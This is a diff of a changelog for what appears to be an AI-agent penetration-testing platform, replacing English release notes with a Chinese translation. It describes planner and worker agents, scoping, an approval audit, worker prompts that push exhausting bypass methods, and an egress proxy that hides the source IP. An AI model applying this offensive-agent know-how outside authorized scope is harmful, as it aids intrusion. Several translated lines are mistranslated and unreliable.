+- **网络搜索获得官方 DeepSeek 源**：它直接重用当前活动的 LLM 配置。它在本质上与其他三个来源不同——DeepSeek 没有直接可调用的搜索 API；搜索仅存在于与 Anthropic 兼容的 API（`web_search_20250305` 服务器端工具）内，由 DeepSeek 的服务器执行。因此它**仅支持官方DeepSeek端点+人择协议**（OpenAI协议端点彻底拒绝服务器端工具），并且每次搜索**消耗一次额外的模型调用**，请求**不经过搜索出口代理**，并且**不计入流量记录**；结果包含**仅标题和链接**（没有片段 - WebFetch 在需要时获取正文）。设置页面记录了这些限制，但**不验证或阻止**；是否满足由用户确认，“测试搜索”按钮运行真实的查询来验证。
 
-### Agent
+### 代理
 
-#### Added
+#### 已添加
 
-- **Workers gain cross-work lookback**: new `search_all_worker_traces` (no need to know the intent_id first — globally keyword-searches the execution processes of all works in this task for matching steps) and `get_worker_trace` (after locking onto a work, lists its step stream, searches in place by keyword, and fetches full content by step_id), used to reuse observations other works saw but never wrote into facts, avoiding duplicate work.
-- **`node_detail` is delegated to workers**: paired with the lookback tools above, once a worker has an intent_id / node id it can directly query that node's full details.
-- **Planning rounds triggered by `add_hint` are now explicitly broadcast**: previously, new hints were only folded into the situation overview for the planner to discover on its own; now one `add_hint` records a trigger for the planner like "human added N strategic hints: …" (a batch counts as one, no per-item spam), and the planner is explicitly told "this round was triggered by new hints" and sees the hint content directly.
+- **工作人员获得跨工作回顾**：新的`search_all_worker_traces`（无需首先知道intent_id - 全局关键字搜索该任务中所有工作的执行过程以查找匹配步骤）和`get_worker_trace`（锁定工作后，列出其步骤流，通过关键字搜索到位，并通过step_id获取完整内容），用于重用其他工作看到但从未写入事实的观察结果，避免重复工作。
+- **`node_detail` 委托给工作人员**：与上面的回溯工具配合使用，一旦工作人员拥有intent_id /节点id，它就可以直接查询该节点的完整详细信息。
+- **由`add_hint`触发的计划轮次现在显式广播**：以前，新提示仅折叠到情况概述中，供计划者自行发现；现在，一个`add_hint`为规划器记录了一个触发器，例如“人类添加了N个策略提示：……”（一批算作一个，没有每项垃圾邮件），并且规划器被明确告知“这一轮是由新提示触发的”并直接看到提示内容。
 
-#### Changed
+#### 改变了
 
-- **The global situation prompt now uses a "loosen up" tone**: encouraging exploratory divergence and timely reporting of cross-intent clues, rather than premature convergence.
-- **Streamlined the worker boundary wording**: a first setback does not mean fully explored — focus on "exhaust the bypass methods within this intent before concluding".
-- `insert_assets` removes the per-asset `related` parameter: its only effect was deciding whether to add the asset to this task's scope, and the value was never persisted (re-registering the same asset voids it, and the UI cannot show what was judged unrelated) — in practice it just made the model do one more judgment that nothing kept.
-- **The test scope (`task_scope`) is no longer affected by the asset coverage toggle**: `insert_assets`' automatic scope insertion (`source='auto'`) runs regardless of whether coverage is enabled, and `add_task_scope` is always provided to the planner / in-task main agent / goal-decomposition agent. Scope is the task's authorization boundary and the filter baseline for asset queries; the coverage toggle should only decide whether to use it as the denominator for metrics, not whether to accumulate scope itself. Previously, turning coverage off disabled both the `auto` and `agent` write paths, leaving `task_scope` with only manually added rows. `list_untested_assets` is still hidden when coverage is off (it is itself a pure coverage view).
+- **全球形势提示现在使用“宽松”语气**：鼓励探索性分歧并及时报告交叉意图线索，而不是过早趋同。
+- **简化了工作边界措辞**：第一次挫折并不意味着完全探索——重点是“在结束之前用尽此意图中的旁路方法”。
+- `insert_assets` 删除了每个资产的 `related` 参数：它的唯一作用是决定是否将资产添加到此任务的范围中，并且该值永远不会持久化（重新注册相同的资产会使它无效，并且 UI 无法显示被判断为不相关的内容） - 实际上，它只是使模型再做一次没有保留的判断。
+- **测试范围 (`task_scope`) 不再受资产覆盖范围切换的影响**：无论是否启用覆盖范围，`insert_assets` 的自动范围插入 (`source='auto'`) 都会运行，并且 `add_task_scope` 始终提供给规划器/任务内主代理/目标分解代理。范围是任务的授权边界，也是资产查询的过滤基线；覆盖范围切换应该只决定是否将其用作指标的分母，而不是是否累积范围本身。以前，关闭覆盖范围会禁用 `auto` 和 `agent` 写入路径，使 `task_scope` 仅保留手动添加的行。当覆盖范围关闭时，`list_untested_assets` 仍然隐藏（它本身就是一个纯覆盖视图）。
 
-#### Fixed
+#### 固定
 
-- **Fixed assets crossing over between tasks** (#59): `list_assets` previously hardcoded the task id to 0 and raw-queried the entire shared asset database, and the model had no way to write scope filters, so assets from other tasks (especially IPs) were treated as this task's targets and testing went astray. Now it only returns assets within the test scope (`task_scope`) of [this task and directly linked tasks], matched by **ownership** rather than literal value: with a root domain in scope, all of its subdomains/services/endpoints are reachable; with a CIDR range in scope, hosts and services inside it are reachable; fetching an out-of-scope asset directly by id likewise fails. Non-task contexts (Auto/pentest) have no scope to rely on and still fall back to the whole database. Also fixed the ownership blind spot where direct-IP hosts (e.g. `http://1.2.3.4/api`) could not be matched by CIDR scopes. The UI's "Test assets" view (filtered by task producer) is unaffected.
-- **Fixed the worker cross-work lookback tools being accidentally removed**: after `search_all_worker_traces` / `get_worker_trace` (and `node_detail`) were added to the worker default toolset, an old "narrow the worker tool surface" migration unbound them again at startup, so workers could not actually get these tools. They have been removed from that unbind list, and databases that already ran the old migration get a one-time re-binding to worker.
-- **Fixed `/btw` side questions occasionally failing to persist**: the side_question checkpoint now strips the NUL (`\u0000`) escape that JSONB does not support before writing, avoiding write errors for content containing that character.
+- **修复了任务之间资产交叉的问题**（#59）：`list_assets` 之前将任务 id 硬编码为 0，并对整个共享资产数据库进行原始查询，并且该模型无法编写范围过滤器，因此来自其他任务（尤其是 IP）的资产被视为该任务的目标，测试误入歧途。现在，它仅返回[此任务和直接链接任务]的测试范围（`task_scope`）内的资产，通过**所有权**而不是文字值进行匹配：在范围内有根域的情况下，其所有subdomains/services/endpoints都是可访问的；范围内的 CIDR 范围内的主机和服务是可达的；直接通过 id 获取超出范围的资产同样会失败。非任务上下文 (Auto/pentest) 没有可依赖的范围，仍然会回退到整个数据库。还修复了直接 IP 主机（例如 `http://1.2.3.4/api`）无法与 CIDR 范围匹配的所有权盲点。 UI 的“测试资产”视图（由任务生成者过滤）不受影响。
+- **修复了工作人员跨工作回顾工具被意外删除的问题**：将 `search_all_worker_traces` / `get_worker_trace`（和 `node_detail`）添加到工作人员默认工具集中后，旧的“缩小工作人员工具表面”迁移在启动时再次取消绑定它们，因此工作人员实际上无法获取这些工具。它们已从该解除绑定列表中删除，并且已经运行旧迁移的数据库将一次性重新绑定到工作线程。
+- **修复了 `/btw` 附带问题偶尔无法持久的问题**：side_question 检查点现在会在写入之前删除 JSONB 不支持的 NUL (`\u0000`) 转义，从而避免包含该字符的内容出现写入错误。
 
-### Triggers
+### 触发器
 
-#### Fixed
+#### 固定
 
-- **Merged trigger sessions deduplicate task descriptions/goals per task**: when multiple tasks are merged into one trigger, the same task's description/goal is no longer repeatedly concatenated into the message, avoiding long goals stacking up and blowing up the context.
+- **合并的触发器会话对每个任务的任务 descriptions/goals 进行重复数据删除**：当多个任务合并到一个触发器中时，同一任务的 description/goal 不再重复连接到消息中，从而避免长目标堆积并破坏上下文。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 
 ## [0.3.9] - 2026-09-11
 
-### Agent
+### 代理
 
-#### Added
+#### 已添加
 
-- The in-task main agent supports **multiple sessions**: create, switch, and independently reset context; every session is interactive.
-- Supports persistent `/btw` **side questions**: ask without interrupting the main line; Q&A is persisted and survives restarts.
-- `spawn_task` adds `source_task_ids`, letting new tasks **read-only inherit** assets and findings from source tasks.
+- 任务内主代理支持**多个会话**：创建、切换和独立重置上下文；每个会话都是互动的。
+- 支持持久`/btw` **支线问题**：不打断主线的情况下提问；问答会持续存在并在重新启动后继续存在。
+- `spawn_task` 添加了 `source_task_ids`，让新任务**只读继承**源任务的资产和结果。
 
-#### Changed
+#### 改变了
 
-- Disabled workers' cross-engagement memory and narrowed their default tool surface: reading context and cross-work retrospection are planning duties; workers only handle execution and write-back of a single intent.
-- Streamlined the worker default prompt; `get_worker_output` dropped the `terminated` and `worker_name` fields; streamlined the `insert_assets` / `list_assets` descriptions.
+- 残疾工作者的交叉参与记忆并缩小了他们的默认工具范围：阅读上下文和跨工作回顾是规划职责；工作人员仅处理单个意图的执行和写回。
+- 简化了worker默认提示； `get_worker_output` 删除了 `terminated` 和 `worker_name` 字段；简化了 `insert_assets` / `list_assets` 描述。
 
-#### Fixed
+#### 固定
 
-- Fixed works being cut short by **idle-spin rounds**: the model sometimes spends an entire round outputting only thinking, with neither content nor tool calls, and the harness sees a natural end (`end_turn` with no `tool_use`), finishing directly as `completed` + empty summary — an unfinished intent breaks halfway, showing up as "the task ended normally but with no written summary". None of the five LLM retry layers can reach it: it is not an error; the same-provider safe-window retry's entry point is "stream failure"; circuit breaking judges success directly when `err == nil`; intent rerun only recognizes `model_error`; the SDK's empty-response retry cannot reach it either, because that layer judges emptiness by "whether any event was yielded", and thinking deltas are themselves events. Now the work's Stop hook recognizes this kind of round and injects a continue instruction, letting the model carry its already-produced thinking into the next step — deliberately not "resend as-is", because such idle spins are usually determined by the prompt and context shape, a stable behavior rather than a random glitch, and resending would just make the model think it all over again.
-- The count reuses the **empty-response retry count** from the LLM page's "Retry & Backoff" (both answer "the model finished but produced nothing of substance", just with different criteria and means), default 2, and `-1` turns it off, reverting to the previous "idle spin means wrap up" behavior. It is a **total** cap per intent, not a consecutive count: the harness itself already limits consecutive idle spins to one push, and the quota only refreshes after a real tool round, so this number guards against "tool → idle spin → push → tool → idle spin" loops burning through the intent budget. When triggered, the log records `[work <worker> · #<intent>] idle-spin round…injecting continue instruction (n/N)`. See `docs/llm-retry-design.md` §1.1 for the design.
-- Fixed the `/btw` context budget and input layout in long conversations; insecure contexts (non-HTTPS access) degrade how side-question request IDs are generated.
+- 修复了因**空闲旋转回合**而缩短的工作：模型有时会花费一整轮仅输出思考，既没有内容也没有工具调用，并且线束看到自然结束（`end_turn`，没有 `tool_use`），直接以 `completed` + 空摘要结束 - 未完成的意图中途中断，显示为“任务正常结束但没有书面摘要”。五个 LLM 重试层都无法到达它：这不是错误；同提供商安全窗口重试的入口点是“流失败”； `err == nil`时直接判断断路成功；意图重新运行仅识别 `model_error`； SDK 的空响应重试也无法到达它，因为该层通过“是否产生任何事件”来判断空，并且认为增量本身就是事件。现在作品的 Stop hook 识别了这种回合，并注入了 continue 指令，让模型将已经产生的思维带入下一步——刻意不“按原样重新发送”，因为这种空闲旋转通常是由提示和上下文形状决定的，是稳定的行为而不是随机故障，重新发送只会让模型重新思考。
+- 该计数重用了 LLM 页面“重试和退避”中的**空响应重试计数**（两者都回答“模型已完成，但没有产生任何实质性内容”，只是使用不同的标准和方法），默认值 2，并且 `-1` 将其关闭，恢复到之前的“空闲旋转意味着结束”行为。这是每个意图的**总**上限，而不是连续计数：线束本身已经将连续空闲旋转限制为一次推送，并且配额仅在真正的工具回合后刷新，因此该数字可以防止“工具→空闲旋转→推送→工具→空闲旋转”循环消耗意图预算。触发时，日志记录`[work <worker> · #<intent>] idle-spin round…injecting continue instruction (n/N)`。有关设计，请参阅 `docs/llm-retry-design.md` §1.1。
+- 修复了长对话中的 `/btw` 上下文预算和输入布局；不安全的上下文（非 HTTPS 访问）会降低附带问题请求 ID 的生成方式。
 
-### Traffic
+### 交通
 
-#### Added
+#### 已添加
 
-- Vulnerabilities support **linking multiple traffic evidence items**, sortable, with notes, and distinguished by role (request/response/corroboration).
-- The report agent **automatically links** relevant traffic evidence before writing the report.
-- Added an Agent **traffic binding toggle**, and completed the evidence handoff between agents.
+- 漏洞支持**链接多个流量证据项**，可排序、带注释、按角色区分（request/response/corroboration）。
+- 报告代理在撰写报告之前**自动链接**相关交通证据。
+- 新增Agent**流量绑定切换**，完成Agent之间的证据交接。
 
-### Tasks
+### 任务
 
-#### Added
+#### 已添加
 
-- Supports **session-level vulnerability retesting**: retests run in independent agent sessions, with run status shown in lists and details.
+- 支持**会话级漏洞重新测试**：重新测试在独立代理会话中运行，运行状态显示在列表和详细信息中。
 
-### Interception
+### 拦截
 
-#### Added
+#### 已添加
 
-- Approval records gain **details and execution audit**: view the tool request context, model/rule initial verdicts, execution output, and parameter fingerprints.
+- 批准记录获得**详细信息和执行审核**：查看工具请求上下文、model/rule 初始判决、执行输出和参数指纹。
 
-### Assets
+### 资产
 
-#### Added
+#### 已添加
 
-- Task test assets support **DSL search**.
+- 任务测试资产支持 **DSL 搜索**。
 
 ### LLM
 
-#### Fixed
+#### 固定
 
-- Fixed the test connection not resending custom session headers, which made opencode zen return 400.
+- 修复了测试连接不重新发送自定义会话标头的问题，这导致 opencode zen 返回 400。
 
-### Network
+### 网络
 
-#### Added
+#### 已添加
 
-- MCP's HTTP transport supports **skipping TLS certificate verification**, making it easier to connect services with self-signed certificates.
+- MCP 的 HTTP 传输支持**跳过 TLS 证书验证**，从而可以更轻松地使用自签名证书连接服务。
 
-### UI
+### 用户界面
 
-#### Added
+#### 已添加
 
-- The session list is grouped by agent, supports expand/collapse and independent pinning; conversations support filtering by agent.
-- The attack chain graph renders compaction (digest) nodes and collapses their members.
+- 会话列表按代理分组，支持expand/collapse和独立固定；对话支持代理过滤。
+- 攻击链图呈现压缩（摘要）节点并折叠其成员。
 
-#### Fixed
+#### 固定
 
-- Fixed the white screen caused by out-of-sync login credentials.
-- The interception notice wording now explicitly marks it as "platform control", avoiding being misread as target-side defense.
+- 修复了由于登录凭据不同步导致的白屏。
+- 拦截通知措辞现在明确将其标记为“平台控制”，避免被误读为目标方防御。
 
-### Deployment and updates
+### 部署和更新
 
-#### Added
+#### 已添加
 
-- Supports **one-click update from the page**: the system settings page gains a "Version & Updates" card, and the top bar shows a notice when a new version is available. The flow is: download the release package → verify `SHA256SUMS` → smoke test → stage → exit and get relaunched by the daemon script to complete the swap, with the page auto-refreshing.
-- Added the daemon startup scripts `start.sh` / `start.bat` as the official launch entry (already shipped in release packages and the Docker image; `install.sh` unchanged). They decide whether to relaunch based on the exit code and forward SIGTERM to artex. Verification and swap logic all live in Go; the scripts stay dumb-simple.
-- Automatic failure fallback: failed verification or smoke test discards the staged file and keeps running the current version; if the new version fails to start 3 times in a row it rolls back to the previous one. The settings page also has manual rollback (note the database schema is not rolled back).
-- Updates only trust GitHub domains and enforce HTTPS; the release source is not configurable; dev builds disable one-click update. GitHub query results are cached for 30 minutes so the top-bar notice does not exhaust the API quota.
+- 支持**页面一键更新**：系统设置页面获得“版本&更新”卡片，当有新版本可用时，顶栏会显示通知。流程为：下载发布包→验证`SHA256SUMS`→冒烟测试→stage→退出并由daemon脚本重新启动完成交换，页面自动刷新。
+- 添加了守护进程启动脚本 `start.sh` / `start.bat` 作为官方启动条目（已在发行包和 Docker 映像中提供；`install.sh` 未更改）。他们根据退出代码决定是否重新启动并将 SIGTERM 转发给 artex。验证和交换逻辑都存在于 Go 中；脚本保持简单。
+- 自动失败回退：验证或冒烟测试失败会丢弃暂存文件并继续运行当前版本；如果新版本连续 3 次启动失败，则会回滚到前一个版本。设置页面还具有手动回滚功能（注意数据库架构不会回滚）。
+- 仅更新信任 GitHub 域并强制执行 HTTPS；发布源不可配置；开发版本禁用一键更新。 GitHub 查询结果会缓存 30 分钟，因此顶部栏通知不会耗尽 API 配额。
 
-#### Known limitations
+#### 已知的限制
 
-- Under Docker only the program is swapped, not the image: toolchains are not upgraded along with it, and recreating the container reverts to the image-bundled version — use `docker compose pull artex` when needed.
-- The `skills/` from the release package are not synced; new built-in skills in the new version do not take effect automatically.
-- Updating means restarting, which interrupts running tasks.
+- 在 Docker 下，仅交换程序，而不是映像：工具链不会随之升级，并且重新创建容器会恢复到映像捆绑版本 - 在需要时使用 `docker compose pull artex`。
+- 发布包中的`skills/`未同步；新版本中新增的内置技能不会自动生效。
+- 更新意味着重新启动，这会中断正在运行的任务。
 
-### Dependencies
+### 依赖关系
 
-#### Changed
+#### 改变了
 
-- Upgraded norma to v0.3.7.
+- 将norma升级为v0.3.7。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 - [@RuoJi6](https://github.com/RuoJi6)
@@ -1074,71 +1074,71 @@ First release of this fork. The engine underneath is still upstream's, but this 
 
 ### LLM
 
-#### Added
+#### 已添加
 
-- The LLM page gains a "Retry & Backoff" tab: both the **count** and the **interval** of all five retry layers are configurable. A failed model call passes, from inside out, through connect retry (SDK; connection reset / timeout / 429 / 5xx before the stream starts), empty-response retry (SDK; a normal end with no content at all, openai format only), same-provider safe-window retry (replaying a broken stream before any output was delivered to the caller), polling circuit breaker (cool down and skip after consecutive failures hit the threshold), and intent rerun (after a worker ends with model_error, the whole intent reruns) — an outer layer only kicks in after the inner ones are exhausted. Each layer has two knobs with unified semantics: empty = use the original default count with exponential backoff; a count = use that count; an interval = switch exponential backoff to a fixed interval; -1 = turn off this layer. The first three layers follow the endpoint and can override the global defaults field by field in each model configuration (pinning only the interval still inherits the global count); circuit breaking and intent rerun are process-level semantics with only one global copy. Changes take effect hot after saving, no restart needed. Leaving everything empty is the current behavior, and upgraded databases are byte-for-byte unchanged (new columns default to 0; absent settings keys mean all defaults). The connection test deliberately does not carry these parameters — it has a 30s hard timeout, and stacking user-configured retries would only misdiagnose a working endpoint as a timeout failure. See `docs/llm-retry-design.md` for the design.
-- Each LLM configuration supports a custom **session header** (`session_header_key`): when non-empty, every LLM request carries this HTTP header whose value is the current run's session id (`conv-<id>` for chat sessions, `exp<x>-worker-i<intent>` for workers, etc.), for gateways that do prompt caching / sticky routing by session-id header. Implementation reads the session id from the request context and injects it, no norma changes needed, and even a shared provider can emit different header values per session. Existing databases get a migration, and the frontend LLM configuration dialog gains an input box.
+- LLM 页面获得“重试和退避”选项卡：所有五个重试层的**计数**和**间隔**都是可配置的。失败的模型调用从内到外依次经过连接重试（SDK；在流开始之前连接重置/超时/429/5xx）、空响应重试（SDK；完全没有内容的正常结束，仅限 openai 格式）、同一提供商安全窗口重试（在任何输出传递给调用者之前重放损坏的流）、轮询断路器（在连续失败命中后冷却并跳过）阈值）和意图重新运行（在工作进程以 model_error 结束后，整个意图重新运行）——外层仅在内部层耗尽后才会启动。每层都有两个具有统一语义的旋钮： 空=使用带有指数退避的原始默认计数；计数 = 使用该计数；间隔 = 将指数退避切换到固定间隔； -1 = 关闭该层。前三层跟随端点，可以在每个模型配置中逐个字段覆盖全局默认值（仅固定间隔仍继承全局计数）；断路和意图重新运行是进程级语义，只有一个全局副本。保存后更改立即生效，无需重启。将所有内容留空是当前的行为，升级后的数据库逐字节不变（新列默认为 0；缺少设置键意味着所有默认值）。连接测试故意不携带这些参数 - 它具有 30 秒的硬超时，并且堆叠用户配置的重试只会将工作端点误诊为超时故障。请参阅 `docs/llm-retry-design.md` 了解设计。
+- 每个 LLM 配置都支持自定义 **会话标头** (`session_header_key`)：当非空时，每个 LLM 请求都携带此 HTTP 标头，其值是当前运行的会话 id（`conv-<id>` 用于聊天会话，`exp<x>-worker-i<intent>` 用于工作人员等），适用于通过会话 id 标头提示缓存/粘性路由的网关。实现从请求上下文中读取会话 ID 并将其注入，不需要进行规范更改，甚至共享提供程序也可以为每个会话发出不同的标头值。现有数据库进行迁移，前端 LLM 配置对话框获得一个输入框。
 
-#### Fixed
+#### 固定
 
-- Fixed saving an LLM configuration failing with `23502` when the session header field was empty: the column is `NOT NULL DEFAULT ''`, but a misplaced `NULLIF($n,'')` wrote an unfilled session header as NULL and tripped the not-null constraint; it now passes the parameter directly with empty-string semantics.
+- 修复了当会话标头字段为空时，保存 LLM 配置失败并显示 `23502`：该列是 `NOT NULL DEFAULT ''`，但放错位置的 `NULLIF($n,'')` 将未填充的会话标头写入为 NULL 并触发非空约束；它现在直接使用空字符串语义传递参数。
 
-### Agent
+### 代理
 
-#### Added
+#### 已添加
 
-- Wall-clock timeout now **wraps up in place**: depending on norma v0.3.6, when `MaxDuration` hits, the running tool is interrupted and the run continues on a live ctx for the wrap-up rounds (writing back identified content + summary, final state timeout), instead of relying on worker/planner's own `maxDur+90s` external hard ctx to kill a stuck run straight into `aborted_tools`. Chat goes through the same harness and gets the same behavior automatically; mainagent has no `MaxDuration` and is unaffected.
-- Stall fallback: when the planner wakes on a heartbeat / no-change wake-up and the whole graph has no open or running intents left, its opening message becomes a stall alarm, clearly stating that no worker is running and no direction is queued, and that this round must produce one or more mutually non-duplicate new intents (zero intents is not allowed).
+- 挂钟超时现在**就地结束**：根据规范 v0.3.6，当 `MaxDuration` 命中时，运行工具会被中断，并且运行会在实时 ctx 上继续进行总结轮次（写回已识别的内容 + 摘要、最终状态超时），而不是依赖 worker/planner 自己的 `maxDur+90s` 外部硬 ctx 来终止直接进入 `aborted_tools` 的卡住运行。聊天通过相同的工具并自动获得相同的行为； mainagent 没有 `MaxDuration` 并且不受影响。
+- 停顿回退：当计划器在心跳/无变化唤醒时唤醒，并且整个图没有留下打开或运行的意图时，其打开消息变成停顿警报，明确指出没有工作人员正在运行并且没有方向排队，并且这一轮必须产生一个或多个相互不重复的新意图（不允许零意图）。
 
-#### Changed
+#### 改变了
 
-- Worker prompt rework: the intent / launch instructions / anchored-asset raw JSON moved into the system prompt, reassembled every round, never compacted away, and continuation no longer depends on the transcript's first message surviving; the launch user message slimmed down to just the global situation overview (degradable, stale-tolerant). The cost is per-intent data mixing into system and losing cross-intent cache reuse — a deliberate trade-off for "never lose the intent".
-- Streamlined planner / worker default bodies and fixed several field issues: the planner distinguishes `recent_done` by status (blocked/exhausted → check the trace before deciding, neither treated as a dead end nor blindly rerun), negative conclusions become "observation / doubtful, not verdict" with evidence checked before acceptance, an unmet goal with no open/running intents must produce output (hard floor), and depth takes priority over coverage; worker negative conclusions only write "observation + tentative reading", the verdict belongs to the planner, and cross-intent clues go into a fact's summary for the planner instead of being chased by the worker itself. Reseeding appends the new defaults as a new version and switches to it; user-customized / old versions are kept in history and can be rolled back.
-- Narrowed the work agent default toolset and the asset write-back hints: workers only handle execution and write-back of a single intent — reading context / cross-work retrospection are planning duties — so `list_facts` / `node_detail` / `list_companies` and the cross-work retrieval tools (`search_all_worker_traces` / `list_worker_traces` / `get_worker_trace`) were removed from their default tools, keeping only `list_findings` (dedup before reporting vulnerabilities) + `add_finding` / `record_fact` + `insert_assets` / `list_assets`; the prompt dropped stale field descriptions that conflict with the `insert_assets` schema (`type=tech`/`on_url`/`props`). Existing databases get a one-time migration stripping the corresponding bindings; the same-named bindings of planner/main are untouched.
+- 工作者提示返工：意图/启动指令/锚定资产原始JSON移入系统提示，每轮重新组装，从未压缩，并且继续不再依赖于记录的第一条消息幸存；启动用户消息精简为全球形势概述（可降解、耐陈旧）。代价是每个意图的数据混合到系统中并失去跨意图的缓存重用——这是“永远不会失去意图”的故意权衡。
+- 简化规划器/工作者默认机构并修复了几个现场问题：规划器通过状态区分`recent_done`（blocked/exhausted → 在决定之前检查踪迹，既不视为死胡同，也不盲目重新运行），负面结论在接受之前检查证据后变成“观察/怀疑，而不是结论”，没有open/running意图的未实现目标必须产生输出（硬地板），深度优先于覆盖范围；工作者否定结论只写“观察+试读”，判决属于规划者，交叉意图的线索进入规划者的事实总结，而不是被工作者自己追捕。重新播种将新的默认值附加为新版本并切换到它；用户定制/旧版本保留在历史记录中并且可以回滚。
+- 缩小了工作代理默认工具集和资产回写提示：工作人员仅处理单个意图的执行和回写 - 读取上下文/跨工作回顾是规划职责 - 因此 `list_facts` / `node_detail` / `list_companies` 和跨工作检索工具 (`search_all_worker_traces` / `list_worker_traces` / `get_worker_trace`) 从默认工具中删除，仅保留 `list_findings` （报告漏洞前进行数据删除）+ `add_finding` / `record_fact` + `insert_assets` / `list_assets`；提示删除了与 `insert_assets` 架构 (`type=tech`/`on_url`/`props`) 冲突的过时字段描述。现有数据库进行一次性迁移，剥离相应的绑定； planner/main 的同名绑定未受影响。
 
-### Exploration graph
+### 探索图
 
-#### Added
+#### 已添加
 
-- **Exploration graph cold-node compression (cold-digest)**: folds old, long-inactive intents / facts into digest nodes shown in `graph_overview`; the original nodes are kept forever and fully restorable by id (lossless storage, presentation-only compression, reversible folding). Hot/cold is determined by reverse reachability + any live branch making it hot, with R=6 rounds of debounce and connected-component grouping; background compression (minor folds uncovered cold blocks, major re-compresses from source and merges fragments) has activity rechecks and cooldown mutual exclusion, never touches the hot path and never overwrites revived nodes. The overview side provides `cold_digests` and the per-asset `cold_index`; `expand_digest` / `expand_index` restore them. Linked / inherited tasks' overviews likewise reuse their own folded views, and `expand_digest` supports cross-task read-only restore. `expand_digest` / `expand_index` go to planner and main agent only, not workers. All with migrations for existing databases.
-- `graph_overview` now outputs `finding_list` in full: findings are a task's highest-value output and usually few per task, so they are now fully included in the overview (unlike facts, which only give a recent window) — planner/worker can see all confirmed vulnerabilities at a glance each round without calling `list_findings`. Each is slimmed to `{id, summary, evidence?, from_intent?, assets?}`, with affected assets given as readable content (url / domain / ip:port) instead of bare ids.
+- **探索图冷节点压缩（cold-digest）**：将旧的、长期不活动的意图/事实折叠到 `graph_overview` 中显示的摘要节点中；原始节点永久保留并可通过 id 完全恢复（无损存储、仅表示压缩、可逆折叠）。 Hot/cold 由反向可达性 + 任何使其变热的活动分支确定，其中 R=6 轮去抖和连接组件分组；后台压缩（较小的折叠未覆盖的冷块，主要从源重新压缩并合并片段）具有活动重新检查和冷却互斥，从不触及热路径，并且从不覆盖恢复的节点。概览侧提供 `cold_digests` 和每资产 `cold_index`； `expand_digest` / `expand_index` 恢复它们。链接/继承任务的概述同样重用它们自己的折叠视图，并且 `expand_digest` 支持跨任务只读恢复。 `expand_digest` / `expand_index` 仅适用于计划员和主代理，不适用于工作者。所有这些都涉及现有数据库的迁移。
+- `graph_overview` 现在完整输出 `finding_list`：结果是任务的最高值输出，通常每个任务很少，因此它们现在完全包含在概述中（与事实不同，事实只提供最近的窗口） - planner/worker 可以在每轮中一目了然地看到所有已确认的漏洞，而无需调用 `list_findings`。每个都被精简为 `{id, summary, evidence?, from_intent?, assets?}`，受影响的资产以可读内容（url / 域 / ip:port）的形式给出，而不是裸露的 ID。
 
-#### Changed
+#### 改变了
 
-- `graph_overview` no longer lists `hosts` flat: the coverage block drops the host list (in large-scope tasks it carried up to 500 host strings per round, of limited value to planning decisions) and keeps only `host_count`; specific hosts are queried on demand via `list_assets`. Added a top-level `done_intents_total` (total finished intents), parallel to `recent_done_intents` which is truncated to ≤15, so the planner knows whether truncation happened when deduplicating.
+- `graph_overview` 不再平坦地列出 `hosts`：覆盖块删除主机列表（在大型任务中，它每轮最多携带 500 个主机字符串，对规划决策的价值有限）并仅保留 `host_count`；通过 `list_assets` 按需查询特定主机。添加了一个顶级`done_intents_total`（完成的意图总数），与被截断至≤15的`recent_done_intents`并行，因此规划器知道去重时是否发生截断。
 
-### Tools
+### 工具
 
-#### Changed
+#### 改变了
 
-- `add_company_scope` default binding changed from worker to planner: defining a company's asset scope is the duty of planning / main control / Auto; workers only execute exploration. Fresh seeds default-bind to mainagent/planner/auto; existing databases get a one-time migration.
-- planner now default-binds `list_assets`: it has both `list_assets` (DSL full-database search) and `list_untested_assets` (untested within scope); existing databases get a one-time backfill that does not override user unbindings.
+- `add_company_scope`默认绑定由worker改为planner：定义公司资产范围为计划/主控/自动职责；工作者只执行探索。新鲜种子默认绑定到mainagent/planner/auto；现有数据库得到一次性迁移。
+- planner 现在默认绑定 `list_assets`：它同时具有 `list_assets`（DSL 全数据库搜索）和 `list_untested_assets`（范围内未经测试）；现有数据库获得一次性回填，不会覆盖用户解除绑定。
 
-### Tasks
+### 任务
 
-#### Added
+#### 已添加
 
-- The task list gains a "Running Workers" column: counts the intent nodes with `state='running'` under that task, with exactly the same semantics as the "Running Workers" in the task details overview; shows 0 when none are running.
+- 任务列表获得“Running Workers”一栏：统计该任务下带有`state='running'`的意图节点，与任务详情概览中的“Running Workers”语义完全相同；当没有运行时显示 0。
 
-### Network
+### 网络
 
-#### Added
+#### 已添加
 
-- Added a **global egress proxy** configuration: all target traffic can egress through one unified global proxy (http/https/socks5, `user:pass` supported). When traffic capture is on, it acts as the upstream of the MITM recording proxy (traffic is still recorded, then egresses via the proxy; both interception and passthrough paths use the upstream and never leak the source IP); when capture is off, it is injected directly into the agent's bash environment and WebFetch (`proxyEnv` gains `ALL_PROXY` for socks5). The configuration lives in the settings KV table (no migration needed); the frontend system settings page gains a "Global proxy" card, independent of the web search proxy and the LLM proxy.
+- 添加了**全局出口代理**配置：所有目标流量都可以通过一个统一的全局代理出口（支持 http/https/socks5、`user:pass`）。当流量捕获开启时，它充当MITM记录代理的上游（流量仍然被记录，然后通过代理传出；拦截和直通路径都使用上游，并且永远不会泄漏源IP）；当捕获关闭时，它会直接注入代理的 bash 环境和 WebFetch（`proxyEnv` 为ocks5 获得 `ALL_PROXY`）。配置位于设置 KV 表中（无需迁移）；前端系统设置页面获得“全局代理”卡，独立于网络搜索代理和 LLM 代理。
 
-### UI
+### 用户界面
 
-#### Fixed
+#### 固定
 
-- Fixed semantic errors in intent status labels: `exhausted` "Exhausted" → "Budget exhausted" (it actually means the step/time budget was cut off midway with only partial results written back, not that the direction was fully explored), `blocked` "Blocked" → "Error" (it actually means model / API / network failures exhausted retries and the intent barely got explored, not target / WAF interception), and added the previously missing `stopped` "Stopped" (a work manually stopped by the user).
+- 修复意图状态标签中的语义错误：`exhausted`“耗尽”→“预算耗尽”（实际上意味着step/time预算被中途切断，只写回部分结果，而不是完全探索了方向），`blocked`“阻塞”→“错误”（实际上意味着模型/ API /网络故障耗尽重试，意图几乎没有被探索，而不是目标/ WAF拦截），并添加了之前缺少的 `stopped`“已停止”（由用户手动停止的工作）。
 
-### Dependencies
+### 依赖关系
 
-#### Changed
+#### 改变了
 
-- Upgraded norma to v0.3.4: MCP tool output gains truncation and disk spilling (see `651b961`); the later v0.3.6 supports in-place wall-clock wrap-up.
